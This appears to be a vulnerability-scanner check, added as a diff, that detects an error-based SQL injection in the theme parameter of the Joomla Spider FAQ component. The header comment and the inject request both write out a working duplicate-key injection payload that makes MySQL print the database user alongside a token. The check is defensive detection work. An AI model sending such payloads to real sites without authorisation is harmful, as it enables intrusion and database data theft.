@@ -1,0 +1,102 @@
+# Joomla! Spider FAQ (com_spiderfaq) "theme" SQL injection (no CVE)
+#
+# The spiderfaqmultiple view of com_spiderfaq pastes the theme parameter into an SQL query, so an appended
+# duplicate-key error trick (SELECT COUNT(*), CONCAT(..., FLOOR(RAND(0)*2)) ... GROUP BY) makes MySQL print an
+# error that contains the text the injected CONCAT built.
+#
+# Detection (QoD 75, only reads), per Joomla! location (web root, /joomla):
+#   1. Control: GET <dir>/index.php?option=com_spiderfaq&view=spiderfaqmultiple&standcat=0&faq_cats=,2,3,&standcatids=&theme=4&searchform=1&expand=0&Itemid=109
+#      must not contain the random token.
+#   2. The same URL with theme=4 and(select 1 from(select count(*),concat((select (select concat(user(),0x<hex of a
+#      random token>,0x7e)) from information_schema.tables limit 0,1),floor(rand(0)*2))x from
+#      information_schema.tables group by x)a)-- - : the decoded token and the page's ">Error:" banner and
+#      "spiderfaq" name in the reply prove that the database evaluated the injected subquery. Only the token
+#      is recorded, never the database user that precedes it.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_joomla_spider_faq_sql_inj_vuln.nasl (GPL-2.0-only);
+# improvement: a random token and a no-injection control instead of a fixed marker.
+uid: 4284f3f2-f64e-4fab-bf34-73a7b2d5a65b
+name: "Joomla! Spider FAQ theme parameter SQL injection"
+description: |
+  The Spider FAQ component (com_spiderfaq) for Joomla! builds an SQL query from the theme parameter of its
+  spiderfaqmultiple view without sanitising it. Under the web root and /joomla, this check first requests the
+  view with a plain theme, then with a theme that appends a duplicate-key subquery embedding a random token
+  written as hex digits. The finding is reported when the error page contains the decoded token, the
+  ">Error:" banner and the component name, which can only come from the database evaluating the injected
+  subquery; the plain request must not contain the token. The requests only read, and the database user the
+  error also shows is not recorded.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, php, mysql, sqli, error-based, spider-faq]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ n: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_spiderfaq&view=spiderfaqmultiple&standcat=0&faq_cats=,2,3,&standcatids=&theme=4&searchform=1&expand=0&Itemid=109"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_spiderfaq&view=spiderfaqmultiple&standcat=0&faq_cats=,2,3,&standcatids=&theme=4%20and%28select%201%20FROM%28select%20count%28*%29,concat%28%28select%20%28select%20concat%28user%28%29,0x{{g.hex}},0x7e%29%29%20FROM%20information_schema.tables%20LIMIT%200,1%29,floor%28rand%280%29*2%29%29x%20FROM%20information_schema.tables%20GROUP%20BY%20x%29a%29--%20-%20&searchform=1&expand=0&Itemid=109"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status == 200 && type_of(ctl.body) == "string" && stridx(ctl.body, g.n) < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let e_inj = stridx(b, g.n) >= 0 && stridx(b, ">Error:") >= 0 && stridx(b, "spiderfaq") >= 0;
+      let e_ctl = stridx(c, g.n) >= 0;
+      #{ ok: inj.status == 200 && e_inj && !e_ctl }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! Spider FAQ theme parameter SQL injection"
+        description: "An injected duplicate-key subquery in the theme parameter of the com_spiderfaq spiderfaqmultiple view made the database print an error containing the random token the subquery built (sent only as hex digits), while the same request with a plain theme did not: the theme value reaches an SQL query unsanitised."
+        remediation: "Remove or update the Spider FAQ component; if no fixed release exists, uninstall it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/index.php?option=com_spiderfaq&view=spiderfaqmultiple with an injected theme subquery returned an error page containing the decoded token {{g.n}}; the plain theme did not"
+      stop: true
